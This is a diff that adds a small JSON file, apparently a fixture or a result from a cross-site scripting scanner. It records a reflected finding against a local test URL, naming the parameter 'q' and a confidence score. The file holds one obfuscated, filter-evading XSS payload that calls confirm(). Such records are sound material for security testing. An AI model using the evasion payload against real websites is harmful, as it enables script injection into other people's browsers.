@@ -1,0 +1,9 @@
+[
+    {
+        "url": "http://localhost:8888/xss/reflect",
+        "parameter": "q",
+        "payload": "<D3V%0aONpOiNtErenter%0a=%0a(confirm)()//v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    }
+]
